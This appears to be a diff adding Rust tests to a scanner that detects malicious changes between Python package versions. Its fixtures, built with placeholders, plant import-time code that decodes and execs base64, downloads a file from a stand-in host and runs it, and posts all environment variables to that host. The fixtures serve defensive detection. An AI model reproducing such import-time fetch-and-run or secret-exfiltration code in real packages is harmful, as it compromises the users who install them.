@@ -312,3 +312,109 @@ fn cli_exit_codes() {
     let v: serde_json::Value = serde_json::from_slice(&out.stdout).unwrap();
     assert_eq!(v["findings"][0]["rule"], "startup-hook.pth-import");
 }
+
+// ---- v0.2 code-capability fixtures (structure of real incidents, harmless placeholders) ----
+
+fn with_client(src: &str) -> Vec<(&'static str, Vec<u8>)> {
+    vec![
+        ("demo/__init__.py", b"from .client import Client\n".to_vec()),
+        ("demo/client.py", src.as_bytes().to_vec()),
+    ]
+}
+
+const CLIENT_V1: &str =
+    "import json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n";
+
+fn has(r: &[(Severity, String)], sev: Severity, rule: &str) -> bool {
+    r.iter().any(|(s, x)| *s == sev && x == rule)
+}
+
+#[test]
+fn litellm_1_82_7_style_decode_exec_in_existing_module() {
+    let d = tempfile::tempdir().unwrap();
+    let old = build_wheel(d.path(), "demo", "1.0", &with_client(CLIENT_V1), None);
+    let bad = format!("import base64\n{CLIENT_V1}exec(base64.b64decode('cHJpbnQoMSk='))\n");
+    let new = build_wheel(d.path(), "demo", "1.1", &with_client(&bad), None);
+    let r = rules(Some(&old), &new);
+    assert!(
+        has(&r, Severity::Critical, "code.import-time.decode-exec"),
+        "{r:?}"
+    );
+}
+
+#[test]
+fn telnyx_style_import_time_fetch_and_run() {
+    let d = tempfile::tempdir().unwrap();
+    let old = build_wheel(d.path(), "demo", "1.0", &with_client(CLIENT_V1), None);
+    let bad = format!(
+        "import urllib.request, subprocess\n{CLIENT_V1}\
+         urllib.request.urlretrieve('https://example.invalid/x.pyz', '/tmp/x.pyz')\n\
+         subprocess.Popen(['python3', '/tmp/x.pyz'])\n"
+    );
+    let new = build_wheel(d.path(), "demo", "1.1", &with_client(&bad), None);
+    let r = rules(Some(&old), &new);
+    assert!(has(&r, Severity::High, "code.import-time.network"), "{r:?}");
+    assert!(has(&r, Severity::High, "code.import-time.process"), "{r:?}");
+}
+
+#[test]
+fn import_time_secrets_and_network_is_critical() {
+    let d = tempfile::tempdir().unwrap();
+    let old = build_wheel(d.path(), "demo", "1.0", &with_client(CLIENT_V1), None);
+    let bad = format!(
+        "import os, requests\n{CLIENT_V1}requests.post('https://example.invalid', data=dict(os.environ))\n"
+    );
+    let new = build_wheel(d.path(), "demo", "1.1", &with_client(&bad), None);
+    let r = rules(Some(&old), &new);
+    assert!(
+        has(
+            &r,
+            Severity::Critical,
+            "code.import-time.secrets-and-network"
+        ),
+        "{r:?}"
+    );
+}
+
+#[test]
+fn new_function_level_network_in_network_package_is_quiet() {
+    let d = tempfile::tempdir().unwrap();
+    let v1 = "import requests\n\ndef get(u):\n    return requests.get(u)\n";
+    let v2 = "import requests\n\ndef get(u):\n    return requests.get(u)\n\ndef post(u):\n    return requests.post(u)\n";
+    let old = build_wheel(d.path(), "demo", "1.0", &with_client(v1), None);
+    let new = build_wheel(d.path(), "demo", "1.1", &with_client(v2), None);
+    let r = rules(Some(&old), &new);
+    assert!(r.is_empty(), "{r:?}");
+}
+
+#[test]
+fn code_in_tests_dir_is_low() {
+    let d = tempfile::tempdir().unwrap();
+    let old = build_wheel(d.path(), "demo", "1.0", &base(), None);
+    let mut files = base();
+    files.push((
+        "demo/tests/test_cli.py",
+        b"import subprocess\nOUT = subprocess.check_output(['true'])\n".to_vec(),
+    ));
+    let new = build_wheel(d.path(), "demo", "1.1", &files, None);
+    let r = rules(Some(&old), &new);
+    assert!(r.iter().all(|(s, _)| *s == Severity::Low), "{r:?}");
+}
+
+#[test]
+fn metadata_drift() {
+    let d = tempfile::tempdir().unwrap();
+    let old = build_wheel(d.path(), "demo", "1.0", &base(), None);
+    let mut files = base();
+    files.push((
+        "demo-1.1.dist-info/entry_points.txt",
+        b"[console_scripts]\ndemo = demo.cli:main\n\n[pytest11]\ndemo = demo.plugin\n".to_vec(),
+    ));
+    let new = build_wheel(d.path(), "demo", "1.1", &files, None);
+    let r = rules(Some(&old), &new);
+    assert!(has(&r, Severity::Medium, "metadata.new-command"), "{r:?}");
+    assert!(
+        has(&r, Severity::High, "metadata.new-autoload-plugin"),
+        "{r:?}"
+    );
+}
